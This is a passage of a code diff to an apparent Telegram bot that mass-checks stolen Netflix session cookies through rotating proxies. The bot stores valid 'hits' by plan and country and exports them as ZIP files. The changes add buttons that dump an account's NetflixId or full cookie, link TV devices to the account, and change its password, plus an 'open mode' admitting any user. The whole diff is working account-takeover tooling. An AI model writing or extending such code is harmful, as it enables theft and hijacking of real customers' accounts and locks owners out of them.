-            "FROM hits ORDER BY timestamp DESC LIMIT 30"
+            "FROM hits ORDER BY timestamp DESC LIMIT 25"
         ).fetchall()
         total = conn.execute("SELECT COUNT(*) FROM hits").fetchone()[0]
         conn.close()
@@ -640,13 +765,26 @@ async def cmd_hits(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
         await update.effective_message.reply_text(f"DB error: {e}")
         return
     if not rows:
-        await update.effective_message.reply_text("No hits stored.")
-        return
-    lines = [f"🗂 <b>{total}</b> hits (latest {len(rows)}):\n"]
-    for email, tier, cc, plan, price, ts in rows:
-        lines.append(
-            f"• <code>{esc(email)}</code> — {esc(plan)} · {esc(tier)} · {esc(cc)}"
+        await update.effective_message.reply_text(
+            "🏆 <b>No hits stored yet.</b>\n"
+            "Run a check first with /check or send a file.",
+            parse_mode=ParseMode.HTML,
         )
+        return
+    lines = [
+        f"🏆 <b>Hits</b>  <i>({total} total)</i>",
+        "━━━━━━━━━━━━━━━━━━━━━━━━━━━",
+        "",
+    ]
+    for email, tier, cc, plan, price, ts in rows:
+        icon = {
+            "ULTRA_PREMIUM": "👑", "PREMIUM": "⭐",
+            "STANDARD": "✳️", "BASIC": "✴️",
+        }.get(tier, "🔸")
+        lines.append(f"{icon} <code>{esc(email)}</code>")
+        lines.append(f"    {esc(plan)} · {esc(cc)}")
+    lines.append("")
+    lines.append("📥 Use <code>/export</code> to download all as ZIP.")
     await update.effective_message.reply_text(
         "\n".join(lines),
         parse_mode=ParseMode.HTML,
@@ -655,7 +793,7 @@ async def cmd_hits(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
 
 
 @restricted
-async def cmd_export(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
+async def cmd_export(update, ctx):
     try:
         conn = sqlite3.connect(DB_PATH)
         rows = conn.execute(
@@ -667,91 +805,177 @@ async def cmd_export(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
         await update.effective_message.reply_text(f"DB error: {e}")
         return
     if not rows:
-        await update.effective_message.reply_text("No hits to export.")
+        await update.effective_message.reply_text("📭 No hits to export.")
         return
 
     results = []
     for email, tier, cc, plan, price, url, cookie in rows:
-        r = CheckResult(
-            status="HIT",
-            email=email,
-            tier=tier,
-            country_code=cc,
-            plan=plan,
-            price=price,
-            login_url=url,
-            cookie=cookie,
-        )
-        results.append(r)
+        results.append(CheckResult(
+            status="HIT", email=email, tier=tier,
+            country_code=cc, plan=plan, price=price,
+            login_url=url, cookie=cookie,
+        ))
 
     buf = build_hits_zip(results)
     await update.effective_message.reply_document(
         document=buf,
-        filename=f"hits_{datetime.now():%Y%m%d_%H%M%S}.zip",
-        caption=f"{len(results)} hits",
+        filename=f"netflix_hits_{datetime.now():%Y%m%d_%H%M%S}.zip",
+        caption=(
+            f"📦 <b>{len(results)}</b> hits grouped by tier/country\n"
+            f"🕒 {datetime.now():%Y-%m-%d %H:%M}"
+        ),
+        parse_mode=ParseMode.HTML,
     )
 
 
 @restricted
-async def cmd_clearhits(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
+async def cmd_clearhits(update, ctx):
     conn = sqlite3.connect(DB_PATH)
     conn.execute("DELETE FROM hits")
     conn.commit()
     conn.close()
-    ST.hits_cache = []
-    await update.effective_message.reply_text("🧹 Cleared.")
+    ST.hits.clear()
+    ST.hit_order.clear()
+    await update.effective_message.reply_text("🧹 <b>All hits cleared.</b>",
+                                             parse_mode=ParseMode.HTML)
 
 
-# ---- TV activation flow ----
+# ===== HIT CARD ACTIONS =====
+async def on_hit_action(update, ctx):
+    q = update.callback_query
+    parts = q.data.split(":")
+    if len(parts) != 3:
+        await q.answer("Invalid", show_alert=False)
+        return
+    _, action, hid_str = parts
+    try:
+        hid = int(hid_str)
+    except ValueError:
+        await q.answer("Invalid")
+        return
+    hit = ST.get_hit(hid)
+    if not hit:
+        await q.answer("Hit expired (too old)", show_alert=True)
+        return
 
-@restricted
-async def cmd_tv(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
-    hits = ST.hits_cache[-100:]
-    if not hits:
-        await update.effective_message.reply_text(
-            "No hits yet. Run /check first."
+    uid = q.from_user.id
+
+    if action == "nfid":
+        await q.answer("Sending NetflixId…")
+        parsed = auto_parse_cookies(hit.cookie)
+        nfid = parsed.get("NetflixId", hit.cookie)
+        await q.message.reply_text(
+            f"🔑 <b>NetflixId</b>\n<code>{esc(nfid)}</code>",
+            parse_mode=ParseMode.HTML,
         )
         return
-    buttons = [
-        [InlineKeyboardButton(f"{h.email} — {h.plan}", callback_data=f"tv:{i}")]
-        for i, h in enumerate(hits[:30])
-    ]
-    buttons.append(
-        [InlineKeyboardButton(f"Try ALL ({len(hits)})", callback_data="tv:all")]
-    )
+
+    if action == "cookie":
+        await q.answer("Sending cookie…")
+        await q.message.reply_text(
+            f"🍪 <b>Full Cookie</b>\n<code>{esc(hit.cookie)}</code>",
+            parse_mode=ParseMode.HTML,
+        )
+        return
+
+    if action == "open":
+        url = (
+            hit.login_url
+            if hit.login_url and hit.login_url != "N/A"
+            else "https://www.netflix.com/login"
+        )
+        await q.answer()
+        await q.message.reply_text(f"🔗 {url}", disable_web_page_preview=True)
+        return
+
+    if action == "tv":
+        ST.flows[uid] = {"type": "tv", "step": "await_code", "hits": [hit]}
+        await q.answer("TV flow started")
+        await q.message.reply_text(
+            f"📺 <b>TV Activation</b>\n"
+            "━━━━━━━━━━━━━━━━━━━━━━━━━━━\n"
+            f"Account: <code>{esc(hit.email)}</code>\n\n"
+            "Send the numeric TV code (e.g. <code>12345678</code>).\n"
+            "<i>Send /cancel to abort.</i>",
+            parse_mode=ParseMode.HTML,
+        )
+        return
+
+    if action == "pw":
+        ST.flows[uid] = {
+            "type": "pw", "step": "await_old",
+            "hit": hit, "old": None, "new": None,
+        }
+        await q.answer("Password flow started")
+        await q.message.reply_text(
+            f"🔐 <b>Password Change</b>\n"
+            "━━━━━━━━━━━━━━━━━━━━━━━━━━━\n"
+            f"Account: <code>{esc(hit.email)}</code>\n\n"
+            "Send the <b>current password</b>.\n"
+            "<i>Your message will be auto-deleted after reading.</i>\n\n"
+            "Send /cancel to abort.",
+            parse_mode=ParseMode.HTML,
+        )
+        return
+
+    await q.answer()
+
+
+# ===== TV FLOW =====
+@restricted
+async def cmd_tv(update, ctx):
+    hits = ST.recent_hits(30)
+    if not hits:
+        await update.effective_message.reply_text("📺 No hits yet. Run a check first.")
+        return
+    buttons = []
+    for h in hits:
+        hid = None
+        for k, v in ST.hits.items():
+            if v is h:
+                hid = k
+                break
+        if hid is None: continue
+        buttons.append([InlineKeyboardButton(
+            f"{h.email} — {h.plan}", callback_data=f"tvpick:{hid}"
+        )])
+    if not buttons:
+        await update.effective_message.reply_text("No hits available.")
+        return
     await update.effective_message.reply_text(
-        "📺 Pick a cookie for TV activation:",
+        "📺 <b>TV Activation</b>\n━━━━━━━━━━━━━━━━━━━━━━━━━━━\nPick a cookie:",
+        parse_mode=ParseMode.HTML,
         reply_markup=InlineKeyboardMarkup(buttons),
     )
 
 
-async def on_tv_pick(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
+async def on_tv_pick(update, ctx):
     q = update.callback_query
     uid = q.from_user.id
-    data = q.data.split(":", 1)[1]
-    if data == "all":
-        hits = ST.hits_cache[-100:]
-    else:
-        hits = [ST.hits_cache[int(data)]]
-    ST.flows[uid] = {"type": "tv", "step": "await_code", "hits": hits}
+    hid = int(q.data.split(":")[1])
+    hit = ST.get_hit(hid)
+    if not hit:
+        await q.answer("Hit expired", show_alert=True)
+        return
+    ST.flows[uid] = {"type": "tv", "step": "await_code", "hits": [hit]}
     await q.edit_message_text(
-        f"Selected {len(hits)} cookie(s).\n"
-        f"Now send the numeric TV code (e.g. 12345678)."
+        f"📺 Send numeric TV code for <code>{esc(hit.email)}</code>.\n\n"
+        "Send /cancel to abort.",
+        parse_mode=ParseMode.HTML,
     )
 
 
 async def _heartbeat(msg, text: str):
     while True:
         await asyncio.sleep(6)
-        try:
-            await msg.edit_text(text)
-        except TelegramError:
-            pass
+        try: await msg.edit_text(text, parse_mode=ParseMode.HTML)
+        except TelegramError: pass
 
 
-async def _run_tv(update: Update, ctx: ContextTypes.DEFAULT_TYPE, hits, code: str):
+async def _run_tv(update, ctx, hits, code: str):
     msg = await update.effective_message.reply_text(
-        f"⏳ Activating code <code>{code}</code> with {len(hits)} cookie(s)…",
+        f"⏳ <b>Activating</b> <code>{code}</code>\n"
+        f"<i>Testing {len(hits)} cookie(s)…</i>",
         parse_mode=ParseMode.HTML,
     )
     hb = asyncio.create_task(
@@ -761,10 +985,7 @@ async def _run_tv(update: Update, ctx: ContextTypes.DEFAULT_TYPE, hits, code: st
         success, message, email = await asyncio.to_thread(
             tv_activate,
             [(h.email, h.cookie) for h in hits],
-            code,
-            ST.proxy_pool,
-            None,
-            None,
+            code, ST.proxy_pool, None, None,
         )
     finally:
         hb.cancel()
@@ -772,73 +993,166 @@ async def _run_tv(update: Update, ctx: ContextTypes.DEFAULT_TYPE, hits, code: st
             await hb
 
     if success:
-        await msg.edit_text(f"✅ {message}", parse_mode=ParseMode.HTML)
-    else:
-        await msg.edit_text(f"❌ {message}")
-
-
-# ---- password flow ----
-
-@restricted
-async def cmd_password(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
-    hits = ST.hits_cache[-100:]
-    if not hits:
-        await update.effective_message.reply_text(
-            "No hits yet. Run /check first."
+        await msg.edit_text(
+            f"✅ <b>Success!</b>\n━━━━━━━━━━━━━━━━━━━━━━━━━━━\n{esc(message)}",
+            parse_mode=ParseMode.HTML,
         )
+    else:
+        await msg.edit_text(
+            f"❌ <b>Failed</b>\n━━━━━━━━━━━━━━━━━━━━━━━━━━━\n{esc(message)}",
+            parse_mode=ParseMode.HTML,
+        )
+
+
+# ===== PASSWORD FLOW =====
+@restricted
+async def cmd_password(update, ctx):
+    hits = ST.recent_hits(30)
+    if not hits:
+        await update.effective_message.reply_text("🔐 No hits yet. Run a check first.")
         return
-    buttons = [
-        [InlineKeyboardButton(f"{h.email} — {h.plan}", callback_data=f"pw:{i}")]
-        for i, h in enumerate(hits[:30])
-    ]
+    buttons = []
+    for h in hits:
+        hid = None
+        for k, v in ST.hits.items():
+            if v is h:
+                hid = k
+                break
+        if hid is None: continue
+        buttons.append([InlineKeyboardButton(
+            f"{h.email} — {h.plan}", callback_data=f"pwpick:{hid}"
+        )])
+    if not buttons:
+        await update.effective_message.reply_text("No hits available.")
+        return
     await update.effective_message.reply_text(
-        "🔐 Pick a cookie to change password for:",
+        "🔐 <b>Password Change</b>\n━━━━━━━━━━━━━━━━━━━━━━━━━━━\nPick a cookie:",
+        parse_mode=ParseMode.HTML,
         reply_markup=InlineKeyboardMarkup(buttons),
     )
 
 
-async def on_pw_pick(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
+async def on_pw_pick(update, ctx):
     q = update.callback_query
     uid = q.from_user.id
-    idx = int(q.data.split(":", 1)[1])
-    hit = ST.hits_cache[idx]
+    hid = int(q.data.split(":")[1])
+    hit = ST.get_hit(hid)
+    if not hit:
+        await q.answer("Hit expired", show_alert=True)
+        return
     ST.flows[uid] = {
-        "type": "pw",
-        "step": "await_old",
-        "hit": hit,
-        "old": None,
-        "new": None,
+        "type": "pw", "step": "await_old",
+        "hit": hit, "old": None, "new": None,
     }
     await q.edit_message_text(
-        f"Selected: <code>{esc(hit.email)}</code>\n\n"
-        f"Send the <b>current password</b>. I'll delete your message after reading.",
+        f"🔐 Password change for <code>{esc(hit.email)}</code>\n\n"
+        "Send the <b>current password</b>.\n"
+        "<i>Your message will be deleted after reading.</i>\n\n"
+        "Send /cancel to abort.",
         parse_mode=ParseMode.HTML,
     )
 
 
-async def _run_pw(update: Update, ctx: ContextTypes.DEFAULT_TYPE, hit, old, new):
-    msg = await update.effective_message.reply_text("⏳ Changing password…")
+async def _run_pw(update, ctx, hit, old, new):
+    msg = await update.effective_message.reply_text(
+        "⏳ <b>Changing password…</b>", parse_mode=ParseMode.HTML
+    )
     parsed = auto_parse_cookies(hit.cookie)
     nfid = parsed.get("NetflixId", "")
-
     if not nfid:
         await msg.edit_text("❌ Could not extract NetflixId from cookie.")
         return
-
     proxy = ST.proxy_pool.get() if ST.proxy_pool.has else None
     success, message = await asyncio.to_thread(
         change_password, nfid, old, new, proxy
     )
     if success:
-        await msg.edit_text(f"✅ {message}")
+        await msg.edit_text(f"✅ <b>Success!</b>\n{esc(message)}",
+                            parse_mode=ParseMode.HTML)
     else:
-        await msg.edit_text(f"❌ {message}")
+        await msg.edit_text(f"❌ <b>Failed</b>\n{esc(message)}",
+                            parse_mode=ParseMode.HTML)
 
 
-# ---- generic handlers ----
+# ===== MENU DISPATCHER =====
+async def menu_check(update, ctx):
+    await update.effective_message.reply_text(
+        "🍿 <b>Start a Check</b>\n"
+        "━━━━━━━━━━━━━━━━━━━━━━━━━━━\n\n"
+        "Send:\n"
+        "• 📁 <b>.txt file</b> — one cookie per line\n"
+        "• 📋 <b>Cookie</b> — paste directly\n"
+        "• 📦 <b>ZIP</b> — with .txt / .json inside\n"
+        "• 💬 <b>Reply</b> with <code>/check</code>\n\n"
+        "<b>Current settings</b>\n"
+        f"👥 Workers: <b>{ST.default_threads}</b>\n"
+        f"🔄 Retries: <b>{ST.default_retries}</b>\n"
+        f"🌐 Proxies: <b>{len(ST.proxy_pool) or 'direct'}</b>",
+        parse_mode=ParseMode.HTML,
+    )
 
+
+async def menu_proxies(update, ctx):
+    alive = ST.proxy_pool.get_alive_proxies()
+    lines = ["🌐 <b>Proxies</b>", "━━━━━━━━━━━━━━━━━━━━━━━━━━━", ""]
+    if alive:
+        lines.append(
+            f"📊 <b>{len(alive)}</b> alive / {ST.proxy_pool.initial_total} loaded"
+        )
+        lines.append(f"🚫 {ST.proxy_pool.killed_count} killed")
+        lines.append("")
+        lines.append("<b>Active</b>")
+        for p in alive[:10]:
+            lines.append(f"• <code>{esc(p)}</code>")
+        if len(alive) > 10:
+            lines.append(f"<i>… {len(alive) - 10} more</i>")
+    else:
+        lines.append("⚠️ <b>No proxies configured</b>")
+        lines.append("All checks will go direct.")
+    lines.extend([
+        "", "━━━━━━━━━━━━━━━━━━━━━━━━━━━",
+        "<b>Commands</b>",
+        "<code>/proxies add &lt;list&gt;</code> — reply to file",
+        "<code>/proxies test</code> — retest",
+        "<code>/proxies clear</code> — remove all",
+    ])
+    await update.effective_message.reply_text(
+        "\n".join(lines), parse_mode=ParseMode.HTML
+    )
+
+
+async def menu_settings(update, ctx):
+    await update.effective_message.reply_text(
+        "⚙️ <b>Settings</b>\n"
+        "━━━━━━━━━━━━━━━━━━━━━━━━━━━\n\n"
+        f"👥 <b>Workers</b>: {ST.default_threads}\n"
+        f"    <i>Max: {MAX_THREADS}</i>\n"
+        f"🔄 <b>Retries</b>: {ST.default_retries}\n"
+        f"📦 <b>Max cookies/job</b>: {MAX_COOKIES_PER_JOB}\n\n"
+        "━━━━━━━━━━━━━━━━━━━━━━━━━━━\n"
+        "<b>Commands</b>\n"
+        "<code>/threads N</code> — set workers\n"
+        "<code>/retries N</code> — set retries\n"
+        "<code>/clearhits</code> — clear hit DB",
+        parse_mode=ParseMode.HTML,
+    )
+
+
+async def handle_menu_button(update, ctx, text: str):
+    if text == MENU_CHECK: await menu_check(update, ctx)
+    elif text == MENU_PROXIES: await menu_proxies(update, ctx)
+    elif text == MENU_SETTINGS: await menu_settings(update, ctx)
+    elif text == MENU_STATUS: await cmd_status(update, ctx)
+    elif text == MENU_HITS: await cmd_hits(update, ctx)
+    elif text == MENU_EXPORT: await cmd_export(update, ctx)
+    elif text == MENU_TV: await cmd_tv(update, ctx)
+    elif text == MENU_PASSWORD: await cmd_password(update, ctx)
+    elif text == MENU_HELP: await cmd_start(update, ctx)
+
+
+# ===== GENERIC HANDLERS =====
 @restricted
-async def handle_document(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
+async def handle_document(update, ctx):
     msg = update.effective_message
     uid = update.effective_user.id
     if uid in ST.flows:
@@ -846,26 +1160,44 @@ async def handle_document(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     text = await extract_text(msg)
     if not text:
         return
-    cookies = split_cookies_from_text(text)
+    cookies = parse_cookie_input(text)
     if not cookies:
-        await msg.reply_text("No cookies found in that file.")
+        await msg.reply_text("❌ No cookies found in that file.")
         return
     await launch_job(update, ctx, cookies)
 
 
 @restricted
-async def handle_text(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
+async def handle_text(update, ctx):
     msg = update.effective_message
     uid = update.effective_user.id
-    text = msg.text or ""
+    text = (msg.text or "").strip()
 
-    # ---- flow intercept ----
+    if not text:
+        return
+
+    # 1. Menu buttons
+    if text in MENU_BUTTONS:
+        if uid in ST.flows:
+            ST.flows.pop(uid, None)
+            with contextlib.suppress(TelegramError):
+                await msg.reply_text(
+                    "⚡ Flow cancelled — switching to menu.",
+                    parse_mode=ParseMode.HTML,
+                )
+        await handle_menu_button(update, ctx, text)
+        return
+
+    # 2. Active flow
     flow = ST.flows.get(uid)
     if flow:
         if flow["type"] == "tv" and flow["step"] == "await_code":
             code = re.sub(r"\D", "", text)[:12]
             if not code:
-                await msg.reply_text("Send digits only.")
+                await msg.reply_text(
+                    "❌ Send digits only (e.g. <code>12345678</code>).",
+                    parse_mode=ParseMode.HTML,
+                )
                 return
             ST.flows.pop(uid, None)
             await _run_tv(update, ctx, flow["hits"], code)
@@ -878,7 +1210,9 @@ async def handle_text(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
                 with contextlib.suppress(TelegramError):
                     await msg.delete()
                 await update.effective_chat.send_message(
-                    "Now send the <b>new password</b>. I'll delete your message.",
+                    "Now send the <b>new password</b>.\n"
+                    "<i>Your message will be deleted after reading.</i>\n\n"
+                    "Send /cancel to abort.",
                     parse_mode=ParseMode.HTML,
                 )
                 return
@@ -890,55 +1224,50 @@ async def handle_text(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
                 await _run_pw(update, ctx, flow["hit"], flow["old"], text)
                 return
 
-    # ---- cookie check ----
-    if (
+    # 3. Cookie input
+    looks_like_cookie = (
         "NetflixId=" in text
         or "nfvdid=" in text
         or "|NetflixId" in text
-    ):
-        cookies = split_cookies_from_text(text)
+        or '"NetflixId"' in text
+        or '"netflixid"' in text.lower()
+    )
+    if looks_like_cookie:
+        cookies = parse_cookie_input(text)
         await launch_job(update, ctx, cookies)
 
 
-# ---- error handler ----
-
-async def on_error(update, ctx: ContextTypes.DEFAULT_TYPE):
+async def on_error(update, ctx):
     log.exception("Unhandled error", exc_info=ctx.error)
 
 
-# ============================================================
-# ==================== BOOTSTRAP =============================
-# ============================================================
-
+# ===== BOOTSTRAP =====
 async def post_init(app):
     init_db(DB_PATH)
     loop = asyncio.get_running_loop()
     loop.set_default_executor(
         ThreadPoolExecutor(max_workers=MAX_THREADS, thread_name_prefix="chk")
     )
-    await app.bot.set_my_commands(
-        [
-            ("start", "Help"),
-            ("check", "Start checking (reply or /check <cookie>)"),
-            ("proxies", "Manage proxies"),
-            ("threads", "Set worker count"),
-            ("retries", "Set retry count"),
-            ("status", "Job status"),
-            ("stop", "Stop job"),
-            ("hits", "Recent hits"),
-            ("export", "Download hits zip"),
-            ("clearhits", "Clear DB"),
-            ("tv", "TV activation"),
-            ("password", "Change password"),
-            ("id", "Your user ID"),
-        ]
-    )
-    log.info(
-        "Ready. allowlist=%s threads=%s retries=%s",
-        sorted(ALLOWED_USER_IDS) or "EMPTY",
-        ST.default_threads,
-        ST.default_retries,
-    )
+    await app.bot.set_my_commands([
+        ("start", "🏠 Main menu"),
+        ("check", "🍿 Start a check"),
+        ("proxies", "🌐 Manage proxies"),
+        ("status", "📊 Job status"),
+        ("stop", "🛑 Stop job"),
+        ("hits", "🏆 Recent hits"),
+        ("export", "📥 Download hits ZIP"),
+        ("tv", "📺 TV activation"),
+        ("password", "🔐 Change password"),
+        ("threads", "👥 Set workers"),
+        ("retries", "🔄 Set retries"),
+        ("clearhits", "🧹 Clear hits DB"),
+        ("cancel", "❌ Cancel active flow"),
+        ("id", "👤 Your ID"),
+    ])
+    if ALLOWED_USER_IDS:
+        log.info("Restricted mode. allowlist=%s", sorted(ALLOWED_USER_IDS))
+    else:
+        log.info("🔓 OPEN MODE — all users allowed")
 
 
 def main():
@@ -959,6 +1288,7 @@ def main():
     app.add_handler(CommandHandler("check", cmd_check))
     app.add_handler(CommandHandler("status", cmd_status))
     app.add_handler(CommandHandler("stop", cmd_stop))
+    app.add_handler(CommandHandler("cancel", cmd_cancel))
     app.add_handler(CommandHandler("threads", cmd_threads))
     app.add_handler(CommandHandler("retries", cmd_retries))
     app.add_handler(CommandHandler("proxies", cmd_proxies))
@@ -969,8 +1299,10 @@ def main():
     app.add_handler(CommandHandler("tv", cmd_tv))
     app.add_handler(CommandHandler("password", cmd_password))
 
-    app.add_handler(CallbackQueryHandler(on_tv_pick, pattern=r"^tv:"))
-    app.add_handler(CallbackQueryHandler(on_pw_pick, pattern=r"^pw:"))
+    app.add_handler(CallbackQueryHandler(on_hit_action, pattern=r"^h:"))
+    app.add_handler(CallbackQueryHandler(on_tv_pick, pattern=r"^tvpick:"))
+    app.add_handler(CallbackQueryHandler(on_pw_pick, pattern=r"^pwpick:"))
+
     app.add_handler(MessageHandler(filters.Document.ALL, handle_document))
     app.add_handler(MessageHandler(filters.TEXT & ~filters.COMMAND, handle_text))
     app.add_error_handler(on_error)
